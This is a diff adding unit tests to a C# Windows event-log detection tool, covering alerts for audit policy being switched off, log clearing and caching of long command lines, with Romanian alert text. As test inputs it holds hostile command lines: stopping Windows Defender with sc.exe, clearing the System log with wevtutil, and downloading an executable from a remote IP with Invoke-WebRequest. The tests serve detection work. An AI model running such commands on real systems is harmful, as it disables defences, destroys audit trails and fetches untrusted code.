@@ -5,6 +5,7 @@ using System.Linq;
 using System.Text;
 using LogAnalyzer.Core.Models;
 using LogAnalyzer.Core.Services;
+using LogAnalyzer.Core.Services.Details;
 using LogAnalyzer.Core.Services.Network;
 using LogAnalyzer.Dfir.Analysis;
 using Xunit;
@@ -16,6 +17,7 @@ namespace LogAnalyzer.UI.Tests
     /// The rules on one event, shared by the live alerts and the session analysis: a real attack is seen however it is spelled, ordinary work raises nothing grave, and a word
     /// in a document name, a comment or a text raises nothing at all.
     /// </summary>
+    [Collection(TimedAloneCollection.Name)]
     public class EventRulesTests
     {
         private const string Sys32 = @"C:\Windows\System32\";
@@ -400,6 +402,53 @@ namespace LogAnalyzer.UI.Tests
             Assert.True(watch.Elapsed < TimeSpan.FromSeconds(6), $"{events.Length} texts took {watch.Elapsed.TotalSeconds:0.0} s");
         }
 
+        /// <summary>
+        /// The live monitoring asks three times about one event (the alert, its sentence, what it repeats): a long text is read once. Told in bytes and not in seconds, which are the same
+        /// on a busy machine: hiding the passwords of a command about which there is nothing to tell was most of its cost.
+        /// </summary>
+        [Fact]
+        public void A_long_text_is_read_once_and_its_passwords_are_hidden_only_when_it_is_shown()
+        {
+            static ParsedEvent Long() => Started(@"C:\Program Files\t\a.exe", "a.exe " + string.Concat(Enumerable.Repeat("eyJ-", 8000)));
+            static long Bytes(Action work)
+            {
+                long before = GC.GetAllocatedBytesForCurrentThread();
+                work();
+                return GC.GetAllocatedBytesForCurrentThread() - before;
+            }
+            EventRules.Judge(Long());   // what is made ready once for the whole program
+            var e = Long();
+            long first = Bytes(() => Assert.Null(EventRules.Judge(e))), again = Bytes(() => Assert.Null(EventRules.Judge(e)));
+            long shown = Bytes(() => EventFacts.Shown(EventFacts.Process(e)!.Command.Text));
+            Assert.True(again < 10_000, $"the second reading took {again} bytes, the first {first}");
+            Assert.True(shown > 0);
+
+            var stop = Started(Sys32 + "sc.exe", "sc.exe stop WinDefend " + new string('x', 9000));
+            Assert.Same(EventRules.Judge(stop), EventRules.Judge(stop));
+        }
+
+        /// <summary>What is remembered is only the last long event, as it was: another text, station, time or policy is judged again.</summary>
+        [Fact]
+        public void A_long_event_that_changed_is_judged_again()
+        {
+            var fill = new string('x', 9000);
+            var e = Started(Sys32 + "wevtutil.exe", "wevtutil cl System " + fill);
+            var first = EventRules.Judge(e)!;
+            Assert.Equal("Medium", first.Severity);
+
+            var approved = new LogMaintenancePolicy([@"LAB\ana"], [new MaintenanceWindow(T0.AddHours(-1), T0.AddHours(1))]);
+            Assert.Equal("Info", EventRules.Judge(e, approved)!.Severity);
+            Assert.Equal("High", EventRules.Judge(e, new LogMaintenancePolicy([], []))!.Severity);
+
+            e.MachineName = "LAB-PC2";
+            Assert.Contains("[LAB-PC2]", EventRules.Judge(e)!.Seen);
+            e.TimeCreated = T0.AddHours(3);
+            Assert.Equal("High", EventRules.Judge(e, approved)!.Severity);   // outside the window
+            var other = Started(Sys32 + "cmd.exe", "cmd.exe /c dir " + fill);
+            (e.Message, e.XmlData) = (other.Message, other.XmlData);
+            Assert.Null(EventRules.Judge(e));
+        }
+
         /// <summary>The name of the file is one word or one text in quotation marks, and the line can go on after a `.</summary>
         [Theory]
         [InlineData("Invoke-WebRequest -Uri http://203.0.113.7/a `\r\n  -OutFile C:\\t\\a.exe", "T1105")]
@@ -439,6 +488,65 @@ namespace LogAnalyzer.UI.Tests
             Assert.Equal("High", EventRules.Judge(Started(Sys32 + "wevtutil.exe", "wevtutil cl System", user: "altul"), policy)!.Severity);
         }
 
+        /// <summary>T14-4: „Ridicată” in „Conturi locale și USB” and missing from the alerts. The step before hiding the traces has the same severity in both places.</summary>
+        [Fact]
+        public void Auditing_switched_off_by_a_person_is_an_alert_with_the_severity_of_the_page()
+        {
+            ParsedEvent off = AuditPolicyChanged("ana", "%%8448"), more = AuditPolicyChanged("ana", "%%8449, %%8451");
+            foreach (var e in new[] { off, AuditPolicyChanged("ana", "%%8450"), MessageOnly(off) })
+            {
+                var j = EventRules.Judge(e)!;
+                var row = Assert.Single(new StandaloneSamAuditEngine().Analyze([e]));
+                Assert.Equal(("High", "T1562.002"), (j.Severity, j.Technique));
+                Assert.Equal((row.FindingType, row.Severity, row.MitreTechniqueId), (j.Title, j.Severity, j.Technique));
+                Assert.Contains(@"din contul „LAB\ana”", j.Seen);
+                Assert.Contains("a fost oprită înregistrarea unor evenimente (categoria, cu numele din Windows: Process Creation)", j.Seen);
+                Assert.Contains("Aflați cine a cerut schimbarea", AlertSteps.Of(j.Explanation));
+                Assert.StartsWith("{who} a oprit înregistrarea", j.Plain);
+            }
+
+            var added = EventRules.Judge(more)!;
+            Assert.Equal(("Medium", ""), (added.Severity, added.Technique));
+            Assert.Contains("nu oprește înregistrarea", added.Seen);
+        }
+
+        /// <summary>Clearing the audit policy writes an event for each category: one alert with the others inside, as the page has one row.</summary>
+        [Fact]
+        public void Auditing_switched_off_category_by_category_is_one_live_alert()
+        {
+            var live = new LiveSecurityMonitoringEngine();
+            var throttle = new LiveAlertThrottle();
+            string[] categories = ["{0cce922b-69ae-11d9-bed3-505054503030}", "{0cce9215-69ae-11d9-bed3-505054503030}", "{0cce9216-69ae-11d9-bed3-505054503030}"];
+            (DetectedIssue Alert, bool Shown) Seen(ParsedEvent e) => live.EvaluateLiveEvent(e) is { } alert ? (alert, throttle.Admit(alert, e)) : default;
+
+            var alerts = categories.Select((c, i) => Seen(AuditPolicyChanged("ana", "%%8448", c, i))).ToList();
+            Assert.Equal([true, false, false], alerts.Select(a => a.Shown));
+            Assert.Equal(3, alerts[0].Alert.RelatedEvents.Count);
+            Assert.Equal("High", alerts[0].Alert.Severity);
+            Assert.Contains("a oprit înregistrarea unor evenimente ale Windows", alerts[0].Alert.Plain);
+
+            Assert.True(Seen(AuditPolicyChanged("altul", "%%8448", categories[0], 3)).Shown);   // another person is another alert
+            Assert.True(Seen(AuditPolicyChanged("ana", "%%8449", categories[0], 4)).Shown);      // and so is a change that stops nothing
+            Assert.Null(Seen(AuditPolicyChanged("LAB-PC$", "%%8449", categories[0], 5)).Alert);
+        }
+
+        [Fact]
+        public void The_audit_policy_set_by_Windows_raises_no_alert_and_planned_work_is_information()
+        {
+            // the group policy, applied again and again by the computer itself
+            Assert.Null(EventRules.Judge(AuditPolicyChanged("LAB-PC$", "%%8449")));
+            Assert.Null(EventRules.Judge(AuditPolicyChanged("SYSTEM", "%%8448, %%8451")));
+            Assert.Null(EventRules.Judge(Event(4719, "AltProgram", "Application", "4719 of another program", Data(("Data", "x")))));
+
+            var policy = new LogMaintenancePolicy([@"LAB\ana"], [new MaintenanceWindow(T0.AddHours(-1), T0.AddHours(1))]);
+            var planned = EventRules.Judge(AuditPolicyChanged("ana", "%%8448"), policy)!;
+            Assert.Equal(("Info", ""), (planned.Severity, planned.Technique));
+            Assert.Contains("planificată", planned.Caution);
+            var unplanned = EventRules.Judge(AuditPolicyChanged("altul", "%%8448"), policy)!;
+            Assert.Equal("High", unplanned.Severity);
+            Assert.Contains("nu se potrivește cu profilul de mentenanță", unplanned.Caution);
+        }
+
         [Fact]
         public void Code_started_in_another_program_outside_its_modules_is_told_only_for_a_program_from_a_user_folder()
         {
@@ -449,4 +557,8 @@ namespace LogAnalyzer.UI.Tests
             Assert.Null(EventRules.Judge(Thread(@"C:\Windows\System32\csrss.exe", "-")));
         }
     }
+
+    /// <summary>Tests with a time limit run after all the others and one at a time: the time is of the rules, not of what else the machine does. The limits stay.</summary>
+    [CollectionDefinition(Name, DisableParallelization = true)]
+    public sealed class TimedAloneCollection { public const string Name = "timed-alone"; }
 }
